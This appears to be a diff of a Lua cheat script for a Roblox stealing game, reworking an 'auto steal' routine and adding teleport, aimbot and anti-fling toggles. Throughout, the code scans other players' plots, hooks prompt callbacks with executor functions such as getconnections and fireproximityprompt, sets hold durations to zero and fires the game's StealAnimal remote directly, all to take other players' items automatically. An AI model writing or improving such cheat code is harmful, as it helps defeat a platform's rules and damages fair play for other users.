-        if ui.state ~= "stealing" then ui.state = "stealing" end
-        local fill = progressFill
-        if fill and fill.Parent then setProgressTarget(progress) end
-        local label = progressPct
-        if label and label.Parent then
-            label.Text = math.floor(progress * 100) .. "%"
+local function isMyPlotByName(plotName)
+    local plotsRoot = getPlotsRoot()
+    if not plotsRoot then return false end
+    local plot = plotsRoot:FindFirstChild(plotName)
+    if not plot then return false end
+    local sign = plot:FindFirstChild("PlotSign")
+    if sign then
+        local yb = sign:FindFirstChild("YourBase")
+        if yb and yb:IsA("BillboardGui") then
+            return yb.Enabled == true
         end
     end
+    return false
+end
 
-    local function flash(state)
-        ui.flashUntil = os.clock() + FLASH_TIME
-        showState(state, true)
-    end
-
-    local function cancelCurrent()
-        Scan.generation = Scan.generation + 1
-        Scan.busy = false
-        Scan.confirming = false
-        ui.flashUntil = 0
-        showState("idle", true)
-    end
-
-    local function unwatchPlots()
-        for _, connection in ipairs(Scan.watch) do pcall(function() connection:Disconnect() end) end
-        Scan.watch = {}
-        Scan.watchRoot = nil
-    end
-
-    local function watchPlots(plotsRoot)
-        if Scan.watchRoot == plotsRoot then return end
-        unwatchPlots()
-        Scan.watchRoot = plotsRoot
-        local function onChange(instance)
-            if instance:IsA("ProximityPrompt") or instance.Name == "PromptAttachment"
-                or instance.Name == "AnimalPodiums" or instance.Name == "Spawn" then
-                Scan.dirty = true
-            end
-        end
-        local function markDirty() Scan.dirty = true end
-        Scan.watch[#Scan.watch + 1] = hubConnect(plotsRoot.DescendantAdded, onChange)
-        Scan.watch[#Scan.watch + 1] = hubConnect(plotsRoot.DescendantRemoving, onChange)
-        Scan.watch[#Scan.watch + 1] = hubConnect(plotsRoot.ChildAdded, markDirty)
-        Scan.watch[#Scan.watch + 1] = hubConnect(plotsRoot.ChildRemoved, markDirty)
-    end
-
-    local function isMyPlot(plot)
-        local sign = plot and plot:FindFirstChild("PlotSign")
-        local yourBase = sign and sign:FindFirstChild("YourBase")
-        return yourBase ~= nil and yourBase:IsA("BillboardGui") and yourBase.Enabled == true
-    end
-
-    local function rebuildPromptList()
-        local prompts, seen = {}, {}
-        local plotsRoot = Workspace:FindFirstChild("Plots")
-        if plotsRoot then
-            watchPlots(plotsRoot)
-            for _, plot in ipairs(plotsRoot:GetChildren()) do
-                if not isMyPlot(plot) then
-                    local podiums = plot:FindFirstChild("AnimalPodiums")
-                    if podiums then
-                        for _, podium in ipairs(podiums:GetChildren()) do
-                            local base = podium:FindFirstChild("Base")
-                            local spawnPart = base and base:FindFirstChild("Spawn")
-                            local attachment = spawnPart and spawnPart:FindFirstChild("PromptAttachment")
-                            if attachment then
-                                for _, prompt in ipairs(attachment:GetChildren()) do
-                                    if prompt:IsA("ProximityPrompt") and not seen[prompt] then
-                                        seen[prompt] = true
-                                        prompts[#prompts + 1] = {prompt = prompt, part = spawnPart, name = podium.Name}
-                                    end
+local function findNearestPrompt()
+    local char = LP.Character
+    if not char then return nil, nil end
+    local root = char:FindFirstChild("HumanoidRootPart")
+    if not root then return nil, nil end
+    local plotsRoot = getPlotsRoot()
+    if not plotsRoot then return nil, nil end
+    local nearestPrompt, nearestDist, nearestName = nil, _huge, nil
+    local rpos = root.Position
+    for _, plot in ipairs(plotsRoot:GetChildren()) do
+        if isMyPlotByName(plot.Name) then continue end
+        local pods = plot:FindFirstChild("AnimalPodiums")
+        if not pods then continue end
+        for _, pod in ipairs(pods:GetChildren()) do
+            pcall(function()
+                local base = pod:FindFirstChild("Base")
+                local spawn = base and base:FindFirstChild("Spawn")
+                if spawn then
+                    local sp = spawn.Position
+                    local dx = sp.X - rpos.X
+                    local dy = sp.Y - rpos.Y
+                    local dz = sp.Z - rpos.Z
+                    local dist = _sqrt(dx*dx + dy*dy + dz*dz)
+                    if dist < nearestDist and dist <= Steal.StealRadius then
+                        local att = spawn:FindFirstChild("PromptAttachment")
+                        if att then
+                            for _, child in ipairs(att:GetChildren()) do
+                                if child:IsA("ProximityPrompt") and child.ActionText and child.ActionText:find("Steal") then
+                                    nearestPrompt = child
+                                    nearestDist = dist
+                                    nearestName = pod.Name
+                                    break
                                 end
                             end
                         end
                     end
                 end
-            end
-        else
-            unwatchPlots()
-        end
-        Scan.list = prompts
-        Scan.listAt = os.clock()
-        Scan.dirty = false
-    end
-
-    local function findNearestPromptS(root, now)
-        local age = now - Scan.listAt
-        if (Scan.dirty and age > LIST_DIRTY_AGE) or age > (#Scan.list == 0 and LIST_EMPTY_AGE or LIST_MAX_AGE) then
-            rebuildPromptList()
-        end
-        local radius = math.min(
-            number(Steal.StealRadius, 0.5, 500, DEFAULT_RADIUS),
-            number(Steal.TriggerRadius, 1, 100, 14)
-        )
-        local origin = root.Position
-        local best, bestName, bestPart, bestDistance = nil, nil, nil, math.huge
-        for _, entry in ipairs(Scan.list) do
-            local prompt, part = entry.prompt, entry.part
-            if prompt.Parent and part.Parent and prompt.Enabled then
-                local blockedUntil = Scan.skip[prompt]
-                if not blockedUntil or blockedUntil <= now then
-                    local distance = (part.Position - origin).Magnitude
-                    if distance <= radius and distance < bestDistance
-                        and string.lower(tostring(prompt.ActionText or "")):find("steal", 1, true) then
-                        best, bestName, bestPart, bestDistance = prompt, entry.name, part, distance
-                    end
-                end
-            end
-        end
-        return best, bestName, bestPart
-    end
-
-    local function getCallbacks(prompt)
-        local cached = Scan.callbacks[prompt]
-        if cached then return cached end
-        local data = {hold = {}, trigger = {}}
-        if type(getconnections) == "function" then
-            local function collect(signal, out)
-                local ok, connections = pcall(getconnections, signal)
-                if not ok or type(connections) ~= "table" then return end
-                for _, connection in ipairs(connections) do
-                    local okFn, callback = pcall(function() return connection.Function end)
-                    if okFn and type(callback) == "function" then out[#out + 1] = callback end
-                end
-            end
-            collect(prompt.PromptButtonHoldBegan, data.hold)
-            collect(prompt.Triggered, data.trigger)
-        end
-        Scan.callbacks[prompt] = data
-        return data
-    end
-
-    local function holdDurationOf(prompt)
-        local original = Scan.holdOrig[prompt]
-        if original == nil then
-            local ok, value = pcall(function() return prompt.HoldDuration end)
-            original = (ok and type(value) == "number") and value or 0
-            Scan.holdOrig[prompt] = original
-        end
-        return original
-    end
-
-    local function prefetchPrompts(root, now)
-        if now < Scan.nextPrefetch then return end
-        Scan.nextPrefetch = now + 0.05
-        local reach = number(Steal.StealRadius, 0.5, 500, DEFAULT_RADIUS) * LEASH_FACTOR
-        local warmed = 0
-        for _, entry in ipairs(Scan.list) do
-            local prompt, part = entry.prompt, entry.part
-            if not Scan.callbacks[prompt] and prompt.Parent and part.Parent
-                and (part.Position - root.Position).Magnitude <= reach then
-                getCallbacks(prompt)
-                holdDurationOf(prompt)
-                warmed = warmed + 1
-                if warmed >= 4 then return end
-            end
-        end
-    end
-
-    local function fireAll(callbacks)
-        for _, callback in ipairs(callbacks) do hubSpawn(callback) end
-    end
-
-    local function getStealRemote()
-        if stealRemote and stealRemote.Parent then return stealRemote end
-        local found = ReplicatedStorageS:FindFirstChild("StealAnimal")
-        stealRemote = (found and found:IsA("RemoteEvent")) and found or nil
-        return stealRemote
-    end
-
-    local function fireSteal(prompt, callbacks, podiumName, attempt)
-        local methods = {}
-        if #callbacks.trigger > 0 then
-            methods[#methods + 1] = function()
-                fireAll(callbacks.trigger)
-                return true
-            end
-        end
-        if type(fireproximityprompt) == "function" then
-            methods[#methods + 1] = function() return pcall(fireproximityprompt, prompt) end
-        end
-        local remote = podiumName and getStealRemote()
-        if remote then
-            methods[#methods + 1] = function() return pcall(function() remote:FireServer(podiumName) end) end
-        end
-        methods[#methods + 1] = function()
-            return pcall(function() prompt:InputHoldBegin(); prompt:InputHoldEnd() end)
-        end
-        return methods[((attempt - 1) % #methods) + 1]()
-    end
-
-    local function confirmSteal(prompt, generation, timeout)
-        local deadline = os.clock() + timeout
-        repeat
-            if isCarrying() or not prompt.Parent or not prompt.Enabled then return true end
-            if generation ~= Scan.generation then return false end
-            RunService.Heartbeat:Wait()
-        until os.clock() >= deadline
-        return isCarrying() or not prompt.Parent or not prompt.Enabled
-    end
-
-    local startNext
-
-    local function beginSteal(prompt, podiumName, part)
-        if Scan.busy or Scan.confirming or not prompt.Parent or not prompt.Enabled then return end
-        Scan.busy = true
-        Scan.busySince = os.clock()
-        Scan.generation = Scan.generation + 1
-        local generation = Scan.generation
-        ui.flashUntil = 0
-        showProgress(0)
-
-        hubSpawn(function()
-            local outcome = "aborted"
-            local callbacks = getCallbacks(prompt)
-            local duration = number(Steal.StealDuration, 0.05, 30, DEFAULT_DURATION)
-            local origHold = holdDurationOf(prompt)
-            if origHold >= 0.05 and origHold < duration then duration = origHold end
-            local leash = number(Steal.StealRadius, 0.5, 500, DEFAULT_RADIUS) * LEASH_FACTOR
-            local started = os.clock()
-            local stopTime = 0.96
-            local stopRadius = number(autoGrabSetDelayRadius, 0.5, 100, 9)
-            local stopAt = Steal.Mode == "NX2" and 0.80 or 0.90
-            local reachedPause = false
-
-            local function alive()
-                return generation == Scan.generation and Steal.AutoStealEnabled
-                    and prompt.Parent ~= nil and prompt.Enabled
-            end
-
-            pcall(function()
-                pcall(function() prompt.HoldDuration = 0 end)
-                fireAll(callbacks.hold)
-
-                while alive() and os.clock() - started < stopTime do
-                    local character = LP.Character
-                    local humanoid = character and character:FindFirstChildOfClass("Humanoid")
-                    local root = getRootS(character)
-                    if not (humanoid and root and part.Parent and canAct(humanoid)) then break end
-                    if isCarrying() then
-                        outcome = "fired"
-                        break
-                    end
-                    local distance = (root.Position - part.Position).Magnitude
-                    if distance > leash then break end
-                    showProgress(math.clamp((os.clock() - started) / duration, 0, stopAt))
-                    RunService.Heartbeat:Wait()
-                end
-
-                if outcome ~= "fired" and alive() then
-                    showProgress(stopAt)
-                    local waitStarted = os.clock()
-                    while alive() and os.clock() - waitStarted <= PAUSE_TIMEOUT do
-                        local character = LP.Character
-                        local humanoid = character and character:FindFirstChildOfClass("Humanoid")
-                        local root = getRootS(character)
-                        if not (humanoid and root and part.Parent and canAct(humanoid)) then break end
-                        if isCarrying() then
-                            outcome = "fired"
-                            break
-                        end
-                        local distance = (root.Position - part.Position).Magnitude
-                        if distance > leash then break end
-                        if distance <= stopRadius then
-                            reachedPause = true
-                            break
-                        end
-                        RunService.Heartbeat:Wait()
-                    end
-                end
-
-                if outcome ~= "fired" and reachedPause and alive() then
-                    local finalStarted = os.clock()
-                    local finalDuration = math.max(duration - stopTime, 0.05)
-                    while alive() do
-                        local character = LP.Character
-                        local humanoid = character and character:FindFirstChildOfClass("Humanoid")
-                        local root = getRootS(character)
-                        if not (humanoid and root and part.Parent and canAct(humanoid)) then break end
-                        if isCarrying() then
-                            outcome = "fired"
-                            break
-                        end
-                        local distance = (root.Position - part.Position).Magnitude
-                        if distance > leash then break end
-                        local finalProgress = math.clamp((os.clock() - finalStarted) / finalDuration, 0, 1)
-                        showProgress(stopAt + finalProgress * (1 - stopAt))
-                        if finalProgress >= 1 then
-                            outcome = fireSteal(prompt, callbacks, podiumName, 1) and "fired" or "missed"
-                            break
-                        end
-                        RunService.Heartbeat:Wait()
-                    end
-                end
             end)
+        end
+    end
+    return nearestPrompt, nearestName
+end
 
-            local delay = number(Steal.StealDelay, 0.03, 5, DEFAULT_DELAY)
-
-            if outcome == "fired" then
-                local pingS = 0.1
-                local okP, seconds = pcall(function() return LP:GetNetworkPing() end)
-                if okP and tonumber(seconds) and tonumber(seconds) > 0 then pingS = tonumber(seconds) end
-                local gap = math.clamp(pingS * 0.6 + 0.015, 0.035, 0.1)
-                Scan.skip[prompt] = os.clock() + gap * 3 + delay
-                Scan.confirming = true
-                hubSpawn(function()
-                    local okConfirm, confirmed = pcall(function()
-                        local result = confirmSteal(prompt, generation, gap)
-                        local retries = 0
-                        while not result and retries < 3 and Steal.AutoStealEnabled and generation == Scan.generation do
-                            retries = retries + 1
-                            if not fireSteal(prompt, callbacks, podiumName, retries + 1) then break end
-                            result = confirmSteal(prompt, generation, gap)
-                        end
-                        return result
-                    end)
-                    if generation ~= Scan.generation then return end
-                    if not okConfirm then confirmed = false end
-                    local t = os.clock()
-                    if confirmed then
-                        Scan.fails[prompt] = nil
-                        Scan.callbacks[prompt] = nil
-                        Scan.skip[prompt] = t + delay
-                        Scan.dirty = true
-                        if Steal.AutoStealEnabled and not Scan.busy then flash("stolen") end
-                    else
-                        local fails = (Scan.fails[prompt] or 0) + 1
-                        Scan.fails[prompt] = fails
-                        Scan.callbacks[prompt] = nil
-                        Scan.skip[prompt] = t + math.min(delay * (2 ^ (fails - 1)), MAX_SKIP)
-                        if Steal.AutoStealEnabled and not Scan.busy then flash("missed") end
-                    end
-                    Scan.confirming = false
-                    if Steal.AutoStealEnabled and not isCarrying() and startNext then
-                        pcall(startNext, os.clock())
-                    end
-                end)
-                if generation ~= Scan.generation then return end
-                Scan.busy = false
-                Scan.cooldownUntil = os.clock()
-                showState("searching", true)
-                return
+local function executeSteal(prompt, podName)
+    if isStealing or not prompt or not prompt.Parent then return end
+    for old in pairs(Steal.Data) do if not old.Parent then Steal.Data[old] = nil end end
+    local data = Steal.Data[prompt]
+    if not data then
+        data = {hold = {}, trigger = {}, ready = true}
+        Steal.Data[prompt] = data
+        pcall(function()
+            if type(getconnections) ~= "function" then return end
+            for _, c in ipairs(getconnections(prompt.PromptButtonHoldBegan)) do
+                if c.Function then table.insert(data.hold, c.Function) end
             end
-
-            local now = os.clock()
-            if outcome == "missed" then
-                local fails = (Scan.fails[prompt] or 0) + 1
-                Scan.fails[prompt] = fails
-                Scan.skip[prompt] = now + math.min(delay * (2 ^ (fails - 1)), MAX_SKIP)
-            else
-                Scan.skip[prompt] = now + delay
-            end
-
-            if generation ~= Scan.generation then return end
-            Scan.busy = false
-            Scan.cooldownUntil = 0
-            if outcome == "missed" then
-                flash("missed")
-            else
-                showState("searching", true)
-            end
-            if Steal.AutoStealEnabled and not isCarrying() and startNext then
-                task.defer(function() pcall(startNext, os.clock()) end)
+            for _, c in ipairs(getconnections(prompt.Triggered)) do
+                if c.Function then table.insert(data.trigger, c.Function) end
             end
         end)
     end
-
-    local function tryStart(now)
-        local character = LP.Character
-        local humanoid = character and character:FindFirstChildOfClass("Humanoid")
-        local root = getRootS(character)
-        if not (humanoid and root and canAct(humanoid)) then return false end
-        local ok, prompt, name, part = pcall(findNearestPromptS, root, now)
-        if ok then pcall(prefetchPrompts, root, now) end
-        if ok and prompt then
-            beginSteal(prompt, name, part)
-            return true
-        end
-        return false
+    if not data.ready then return end
+    local generation = autoStealGeneration
+    data.ready = false
+    isStealing = true
+    autoStealStartedAt = _tick()
+    autoStealLastActivity = autoStealStartedAt
+    local function active()
+        return generation == autoStealGeneration and isStealing and Steal.AutoStealEnabled
+            and _mySession == _G.RivalHubSession
     end
+    local function distance()
+        if not prompt.Parent or not prompt.Parent.Parent then return nil end
+        local char = LP.Character
+        local root = char and char:FindFirstChild("HumanoidRootPart")
+        local hum = char and char:FindFirstChildOfClass("Humanoid")
+        if not root or not hum or hum.Health <= 0 then return nil end
+        local parent = prompt.Parent
+        local part = parent:IsA("BasePart") and parent or parent.Parent
+        if not part or not part:IsA("BasePart") then return nil end
+        return (root.Position - part.Position).Magnitude
+    end
+    local function valid()
+        if not active() then return false end
+        local d = distance()
+        return d ~= nil and d <= Steal.StealRadius
+    end
+    task.spawn(function()
+        local success, err = pcall(function()
+            updateStealProgress(0, "STEALING")
+            for _, fn in ipairs(data.hold) do task.spawn(fn) end
+            local started = _tick()
+            local duration = Steal.StealDuration
+            local stopTime = getAutoStealDuration()
+            while valid() and _tick() - started < stopTime do
+                updateStealProgress((_tick() - started) / duration, "STEALING")
+                task.wait()
+            end
+            if not valid() then return end
+            local stopProgress = _clamp(stopTime / duration, 0, 1)
+            updateStealProgress(stopProgress, "APPROACH")
+            local deadline = _tick() + math.max(2.99 - stopTime - math.max(duration - stopTime, 0), 0.05)
+            while valid() do
+                local d = distance()
+                if d and d <= 9 then break end
+                if _tick() >= deadline then return end
+                task.wait()
+            end
+            if not valid() then return end
+            local fillStart = _tick()
+            local fillDuration = math.max(duration - stopTime, 0.05)
+            while valid() do
+                local fp = _clamp((_tick() - fillStart) / fillDuration, 0, 1)
+                updateStealProgress(stopProgress + fp * (1 - stopProgress), "STEALING")
+                if fp >= 1 then break end
+                task.wait()
+            end
+            if not valid() then return end
+            for _, fn in ipairs(data.trigger) do task.spawn(fn) end
+            local remote = ReplicatedStorage:FindFirstChild("StealAnimal")
+            if remote and remote:IsA("RemoteEvent") and podName then pcall(function() remote:FireServer(podName) end) end
+            if #data.trigger == 0 then
+                if type(fireproximityprompt) == "function" then pcall(fireproximityprompt, prompt)
+                else pcall(function() prompt:InputHoldBegin(); prompt:InputHoldEnd() end) end
+            end
+            updateStealProgress(1, "COMPLETE")
+            task.wait(0.12)
+        end)
+        data.ready = true
+        if generation == autoStealGeneration then
+            isStealing = false
+            autoStealStartedAt = 0
+            autoStealLastActivity = _tick()
+            updateStealProgress(0, "READY")
+        end
+        if not success then warn("[MVP Auto Steal] " .. tostring(err)) end
+    end)
+end
+function startAutoSteal()
+    Steal.StealRadius = autoStealVariant == 6 and 10 or CONFIG.STEAL_RANGE
+    Steal.AutoStealEnabled = true
+    CONFIG.AUTO_STEAL_ENABLED = true
+    autoStealLastActivity = _tick()
 
-    local function step()
-        if not Steal.AutoStealEnabled or Scan.confirming or isCarrying() then return end
-        local now = os.clock()
+    if stealConnection and not stealConnection.Connected then
+        stealConnection = nil
+    end
+    if stealConnection then return true end
 
-        if Scan.busy then
-            local timeout = math.max(3.5, number(Steal.StealDuration, 0.05, 30, DEFAULT_DURATION) + PAUSE_TIMEOUT + 1.5)
-            if now - Scan.busySince > timeout then cancelCurrent() end
+    stealConnection = RunService.Heartbeat:Connect(function()
+        if _mySession ~= _G.RivalHubSession then
+            stopAutoSteal()
             return
         end
-        if now < Scan.cooldownUntil then return end
+        if not CONFIG.AUTO_STEAL_ENABLED then return end
 
-        if not tryStart(now) and now >= ui.flashUntil then showState("searching") end
-    end
+        if not Steal.AutoStealEnabled then
+            Steal.AutoStealEnabled = true
+        end
 
-    startNext = function(now)
-        if not Steal.AutoStealEnabled or Scan.busy or Scan.confirming or isCarrying() then return end
-        tryStart(now)
-    end
+        if isStealing then
+            if autoStealStartedAt > 0 and (_tick() - autoStealStartedAt) > 6 then
+                autoStealGeneration = autoStealGeneration + 1
+                isStealing = false
+                autoStealStartedAt = 0
+                for _, data in pairs(Steal.Data) do
+                    data.ready = true
+                end
+                updateStealProgress(0, "READY")
+            end
+            return
+        end
 
-    function resetAutoStealState()
-        cancelCurrent()
-        Scan.cooldownUntil = 0
-        Scan.dirty = true
-    end
+        local p, name = findNearestPrompt()
+        if p then
+            autoStealLastActivity = _tick()
+            executeSteal(p, name)
+        end
+    end)
+    return true
+end
 
-    function startAutoSteal()
-        Steal.AutoStealEnabled = true
-        CONFIG.AUTO_STEAL_ENABLED = true
-        Steal.StealRadius = CONFIG.STEAL_RANGE
-        cancelCurrent()
-        Scan.cooldownUntil, Scan.dirty = 0, true
-        if Conns.autoSteal then pcall(function() Conns.autoSteal:Disconnect() end) end
-        if Conns.autoStealCarry then pcall(function() Conns.autoStealCarry:Disconnect() end) end
-        Conns.autoStealCarry = hubConnect(LP:GetAttributeChangedSignal("Stealing"), function()
-            if not Steal.AutoStealEnabled or isCarrying() then return end
-            Scan.dirty = true
-            task.defer(startNext, os.clock())
-        end)
-        Conns.autoSteal = hubConnect(RunService.Heartbeat, function()
-            pcall(step)
-        end)
-        return true
+function stopAutoSteal()
+    autoStealGeneration = autoStealGeneration + 1
+    if stealConnection then
+        pcall(function() stealConnection:Disconnect() end)
+        stealConnection = nil
     end
+    isStealing = false
+    autoStealStartedAt = 0
+    autoStealLastActivity = _tick()
+    Steal.AutoStealEnabled = false
+    CONFIG.AUTO_STEAL_ENABLED = false
+    for _, data in pairs(Steal.Data) do data.ready = true end
+    updateStealProgress(0, "READY")
+end
 
-    function stopAutoSteal()
-        Steal.AutoStealEnabled = false
-        CONFIG.AUTO_STEAL_ENABLED = false
-        cancelCurrent()
-        if Conns.autoSteal then pcall(function() Conns.autoSteal:Disconnect() end); Conns.autoSteal = nil end
-        if Conns.autoStealCarry then pcall(function() Conns.autoStealCarry:Disconnect() end); Conns.autoStealCarry = nil end
-        unwatchPlots()
-        Scan.list, Scan.listAt, Scan.dirty = {}, 0, true
-        Scan.callbacks = setmetatable({}, {__mode = "k"})
-        Scan.skip = setmetatable({}, {__mode = "k"})
-        Scan.fails = setmetatable({}, {__mode = "k"})
-        Scan.holdOrig = setmetatable({}, {__mode = "k"})
-    end
+if autoStealSupervisorConn then
+    pcall(function() autoStealSupervisorConn:Disconnect() end)
+end
+autoStealSupervisorElapsed = 0
+do
+    autoStealSupervisorConn = RunService.Heartbeat:Connect(function(dt)
+        if _mySession ~= _G.RivalHubSession then
+            if autoStealSupervisorConn then
+                pcall(function() autoStealSupervisorConn:Disconnect() end)
+                autoStealSupervisorConn = nil
+            end
+            return
+        end
+
+        autoStealSupervisorElapsed = autoStealSupervisorElapsed + dt
+        if autoStealSupervisorElapsed < 0.5 then return end
+        autoStealSupervisorElapsed = 0
+
+        if CONFIG.AUTO_STEAL_ENABLED then
+            local alive = stealConnection and stealConnection.Connected
+            if not alive or not Steal.AutoStealEnabled then
+                pcall(startAutoSteal)
+            elseif isStealing and autoStealStartedAt > 0 and (_tick() - autoStealStartedAt) > 6 then
+                autoStealGeneration = autoStealGeneration + 1
+                isStealing = false
+                autoStealStartedAt = 0
+                for _, data in pairs(Steal.Data) do
+                    data.ready = true
+                end
+                updateStealProgress(0, "READY")
+            end
+        end
+    end)
 end
 
 medusaDebounce = false
 medusaLastUsed = 0
 dropActive = false
 lastDropTime = 0
-local _dropMobileVisualToken = 0
-local function setDropMobileVisual(active, lingerAfterStop)
-    _dropMobileVisualToken = _dropMobileVisualToken + 1
-    local token = _dropMobileVisualToken
-    if mobSetDropBR then mobSetDropBR(active or lingerAfterStop == true) end
-    if not active and lingerAfterStop then
-        task.delay(0.65, function()
-            if token == _dropMobileVisualToken and not dropActive and mobSetDropBR then
-                mobSetDropBR(false)
-            end
-        end)
-    end
-end
 lastMoveDir = _V3new(0,0,0)
 origFOV = nil
+fovEnabled = false
+fovValue = 70
+customFovConn = nil
 
 _anyKeyListening = false
+_aimbotConn = nil
+_prevAutoRotate = nil
+tpBatConn = nil
+tpBatPrevAutoRotate = nil
+tpBatHitCD = false
+TP_BAT_SWING_CD = 0.08
 
 enemySpeedConn = nil
 movementLoop = nil
 steppedConn = nil
 alConn = nil
 arConn = nil
-fovConn = nil
+infJumpConn = nil
+stretchConn = nil
+stretchFovConn = nil
+antiLagDescConn = nil
+medusaResetConns = {}
 dropConnections = {}
 enemySpeedLabels = {}
-Conns = {autoSteal = nil, autoStealCarry = nil, batCounter = nil, anchor = {}, progress = nil, autoLeft = nil, autoRight = nil}
+Conns = {autoSteal = nil, batCounter = nil, anchor = {}, progress = nil, autoLeft = nil, autoRight = nil}
 keyButtonRefs = {}
-local function getKeybindDisplayName(entry)
-    local key = entry and entry.gp
-    if typeof(key) ~= "EnumItem" or key == Enum.KeyCode.Unknown then
-        key = entry and entry.kb
-    end
-    if typeof(key) ~= "EnumItem" or key == Enum.KeyCode.Unknown then return "None" end
-    return key.Name
-end
 progressFill = nil
-_pfCur, _pfTarget, _pfConn = 0, 0, nil
-function setProgressTarget(v)
-    v = math.clamp(tonumber(v) or 0, 0, 1)
-    _pfTarget = v
-    local currentFill = progressFill
-    if currentFill and currentFill.Parent then
-        currentFill.BackgroundColor3 = (v > 0) and Color3.fromRGB(230, 230, 230) or Color3.fromRGB(50, 50, 50)
-    end
-    if v < _pfCur then
-        _pfCur = v
-        local f = progressFill
-        if f and f.Parent then f.Size = UDim2.new(v, 0, 1, 0) end
-    end
-    if not (_pfConn and _pfConn.Connected) then
-        _pfConn = hubConnect(RunService.RenderStepped, function(dt)
-            if _pfCur == _pfTarget then return end
-            local f = progressFill
-            if not (f and f.Parent) then _pfCur = _pfTarget return end
-            _pfCur = _pfCur + (_pfTarget - _pfCur) * (1 - math.exp(-dt * 16))
-            if math.abs(_pfTarget - _pfCur) < 0.002 then _pfCur = _pfTarget end
-            f.Size = UDim2.new(_pfCur, 0, 1, 0)
-        end)
-    end
-end
-
-function newSmoothMover(f)
-    local conn, xs, ys, tx, ty, cx, cy
-    local mover = {}
-    function mover.move(nxs, nx, nys, ny)
-        xs, ys, tx, ty = nxs, nys, nx, ny
-        if not (conn and conn.Connected) then
-            cx, cy = f.Position.X.Offset, f.Position.Y.Offset
-            conn = hubConnect(RunService.RenderStepped, function(dt)
-                local a = 1 - math.exp(-dt * 30)
-                cx = cx + (tx - cx) * a
-                cy = cy + (ty - cy) * a
-                f.Position = UDim2.new(xs, _floor(cx + 0.5), ys, _floor(cy + 0.5))
-            end)
-        end
-    end
-    function mover.stop()
-        if conn then
-            conn:Disconnect()
-            conn = nil
-            if tx then f.Position = UDim2.new(xs, tx, ys, ty) end
-        end
-    end
-    return mover
-end
 progressPct = nil
-progressRadiusLabel = nil
+progressStatus = nil
+progressTween = nil
 pbFrame = nil
+stealHud = {value = 0, state = "READY", statsText = "-- FPS  ·  PING: -- MS"}
 speedLabel = nil
-_orsEngineSpeed = 0
 modeValLbl = nil
-laggerValLbl = nil
-modeTitleLbl = nil
-laggerTitleLbl = nil
-modeRowRef, laggerRowRef, modeBadgeRef, laggerBadgeRef = nil, nil, nil, nil
-tpDownSetVisual = nil
-instaResetSetVisual = nil
-normalBox, carryBox, laggerBox, lagger2Box, radInput, uiScaleBox, batAimbotSpeedBox, buttonScaleBox = nil, nil, nil, nil, nil, nil, nil, nil
-dropModeBtnRef = nil
+normalBox, carryBox, laggerBox, lagger2Box, radInput, batSpeedBox, uiScaleBox = nil, nil, nil, nil, nil, nil, nil
+modeSelectBtn, dropModeBtnRef = nil, nil
 autoBatSetVisual, autoLeftSetVisual, autoRightSetVisual, setBatCounterVisual, setMedusaVisual = nil, nil, nil, nil, nil
 setAntiRagVisual, setUnwalkVisual, setAntiLagVisual, setLockUIVisual, setInstaGrab = nil, nil, nil, nil, nil
+infJumpSetVisual = nil
+infJumpModeBtn = nil
+autoStealModeBtn = nil
 setAntiDieVisual = nil
+autoTpSetVisual = nil
+setAntiBatVisual = nil
+setAntiFlingVisual = nil
 setESPVIsual = nil
 setESPLineVisual = nil
-mobSetAutoBat, mobSetAutoLeft, mobSetAutoRight, mobSetDropBR, mobSetTpDown, mobSetCarry, mobSetLagger1, mobSetLagger2 = nil, nil, nil, nil, nil, nil, nil, nil
+mobSetAutoBat, mobSetAutoLeft, mobSetAutoRight, mobSetDropBR, mobSetTpDown, mobSetCarry, mobSetLagger1, mobSetLagger2, mobSetBatV2, mobSetBatBypassV2, mobSetFloat = nil, nil, nil, nil, nil, nil, nil, nil, nil, nil, nil
 miniBtn, main, gui = nil, nil, nil
 MobilePanel = nil
-instaResetFloatingButton = nil
 showGui = nil
 hideGui = nil
 mainUIScale = nil
 animSelectorLabel = nil
+pbScale = nil
+tabButtons = nil
+colorSelectorLabel = nil
 
 GAMEPAD_KEYS = {
     [Enum.KeyCode.ButtonA] = true, [Enum.KeyCode.ButtonB] = true,
@@ -2350,70 +3635,272 @@ end
 function kbMatch(entry, kc)
     return kc and (kc == entry.kb or (entry.gp and kc == entry.gp))
 end
-local function clearDuplicateKeybinds(changedEntry, slot)
-    if not changedEntry or (slot ~= "kb" and slot ~= "gp") then return end
-    local key = changedEntry[slot]
-    if not key then return end
-    for _, entry in pairs(KB) do
-        if entry ~= changedEntry and entry[slot] == key then
-            entry[slot] = nil
+
+function updateStealProgress(value, state)
+    value = _clamp(tonumber(value) or 0, 0, 1)
+    state = state or "READY"
+    stealHud.value, stealHud.state = value, state
+    if progressFill then
+        progressFill.Size = UDim2.new(value, 0, 1, 0)
+        progressFill.BackgroundColor3 = Color3.fromRGB(205, 205, 210)
+        local shine = progressFill:FindFirstChild("ShineOverlay")
+        if shine then
+            shine.Position = UDim2.new(math.clamp(value - 0.28, -0.15, 0.72), 0, 0, 0)
+        end
+    end
+    if progressPct then
+        local pct = _floor(value * 100 + 0.5)
+        progressPct.Text = "AUTO STEAL  " .. tostring(pct) .. "%"
+        progressPct.TextColor3 = Color3.fromRGB(0, 0, 0)
+    end
+    if progressStatus then
+        progressStatus.Text = state == "APPROACH" and "GET CLOSER" or state
+        progressStatus.TextColor3 = Color3.fromRGB(255, 255, 255)
+    end
+end
+
+function resetProgressBar()
+    updateStealProgress(0, "READY")
+end
+
+local function doTpDown()
+    pcall(function()
+        local char = LP.Character
+        if not char then return end
+        local root = char:FindFirstChild("HumanoidRootPart")
+        if not root then return end
+        local _, yaw = root.CFrame:ToEulerAnglesYXZ()
+        root.CFrame = _CFnew(root.Position.X, -7, root.Position.Z) * CFrame.Angles(0, yaw, 0)
+        root.AssemblyLinearVelocity = _V3zero
+        root.AssemblyAngularVelocity = _V3zero
+    end)
+end
+
+_G._VynxRunTPDown = doTpDown
+
+autoTpDownEnabled = false
+autoTpHeight = 20
+autoTpDownConn = nil
+lastAutoTpDownAt = 0
+instantResetBusy = false
+lastInstantResetAt = 0
+
+local function setAutoTpDown(enabled)
+    autoTpDownEnabled = enabled == true
+    if autoTpDownConn then autoTpDownConn:Disconnect(); autoTpDownConn = nil end
+    if not autoTpDownEnabled then return end
+    autoTpDownConn = RunService.Heartbeat:Connect(function()
+        if not autoTpDownEnabled then return end
+        local char = LP.Character
+        local hum = char and char:FindFirstChildOfClass("Humanoid")
+        local root = char and char:FindFirstChild("HumanoidRootPart")
+        if not hum or not root or hum.Health <= 0 then return end
+        if hum.FloorMaterial ~= Enum.Material.Air or root.Position.Y < autoTpHeight then return end
